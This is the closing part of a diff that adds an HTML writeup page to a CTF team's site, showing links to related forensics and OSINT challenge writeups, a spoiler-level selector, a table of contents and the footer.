+      </section>
+
+      <section class="related" aria-labelledby="rel-h">
+          <h2 class="sech" id="rel-h">Related writeups</h2>
+          <div class="frame"><ul class="wlist">
+            <li><a href="the-assailant.html"><span class="wt">The Assailant</span><span class="ws">Disk + memory forensics behind a 13-question nc checker</span><span class="wb">A 30 GB ext4 image and a 3.5 GB Ubuntu 24.04 memory dump, with the flag gated behind a 13-question nc checker (each answer behind a trivial modular PoW). The attacker unlocked a Werkzeug debugger by PIN, ran a SUID helper via a test; command injection to fetch loer.sh, which dropped libraries into /dev/shm. A carved deleted PDF holds a decoy flag; the real one appears only after Q13.</span><span class="wm">DFIR, bi0sCTF 2026</span></a></li>
+            <li><a href="flt.html"><span class="wt">Fl!t</span><span class="ws">Carving a certutil-dropped ArduPilot flight log out of a disk image</span><span class="wb">ArduPilot drone flight logs reached the machine through a certutil download. Carving and parsing the .bin logs recovers two short flights with a DO_REPOSITION waypoint, and the reconstructed flight track spells out the answer.</span><span class="wm">DFIR, bi0sCTF 2026</span></a></li>
+            <li><a href="compoundpanel.html"><span class="wt">CompoundPanel</span><span class="ws">Find the one live feed on the panel</span><span class="wb">Six feeds share repeated station addresses, but only one board has a green &gt;&gt; cursor. Its flagged row, its terminal (Penn Station) and a ten-value gauge brute force unlock the server-side validator.</span><span class="wm">OSINT, L3m0n CTF 2026</span></a></li>
+          </ul></div>
+        </section>
+      <nav class="pn" aria-label="More from bi0sCTF 2026">
+          <a href="flt.html"><span>Previous</span><b>Fl!t</b></a>
+          <a href="the-assailant.html"><span>Next</span><b>The Assailant</b></a>
+        </nav>
+    </article>
+
+    <aside class="rail" aria-label="Writeup tools">
+      <div class="rail-box spoil-box">
+        <fieldset class="spoil">
+          <legend>How much to show</legend>
+          <div class="seg">
+            <label><input type="radio" name="lvl" value="none">None</label>
+            <label><input type="radio" name="lvl" value="hints" checked>Hints</label>
+            <label><input type="radio" name="lvl" value="all">Everything</label>
+          </div>
+          <p class="meta" id="lvlHelp" aria-live="polite"></p>
+        </fieldset>
+      </div>
+      <nav class="rail-box tocbox" aria-labelledby="toc-h">
+        <h2 id="toc-h">On this page</h2>
+        <ul class="toc">
+            <li><a href="#tldr">TL;DR</a></li>
+            <li><a href="#summary">Summary</a></li>
+            <li><a href="#evidence">Evidence</a></li>
+            <li><a href="#initial-access-the-repo">Initial access: the repo</a></li>
+            <li><a href="#the-process-chain-security-4688">The process chain (Security 4688)</a></li>
+            <li><a href="#prefetch">Prefetch</a></li>
+            <li><a href="#persistence">Persistence</a></li>
+            <li><a href="#reversing-the-two-binaries">Reversing the two binaries</a></li>
+            <li><a href="#things-that-look-suspicious-but-aren39t">Things that look suspicious but aren&#39;t</a></li>
+            <li><a href="#checker">Checker</a></li>
+            <li><a href="#takeaways">Takeaways</a></li>
+            <li><a href="#flag-sec">Flag</a></li>
+          </ul>
+      </nav>
+    </aside>
+  </div>
+  </div>
+</main>
+
+<footer class="foot">
+  <div class="wrap">
+    <div>
+      <a href="../index.html" class="foot-brand"><img src="../images/brand/logo-96.webp" alt="" width="28" height="28" />NxT_CTFs</a>
+      <p>A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="foot-links">
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+    <div class="foot-bottom">
+      <span>&copy; 2026 NxT_CTFs. Break things. Capture flags.</span>
+      
+    </div>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=e6b95de2" defer></script>
+<script src="../js/writeup.js?v=6e543b59" defer></script>
+</body>
+</html>
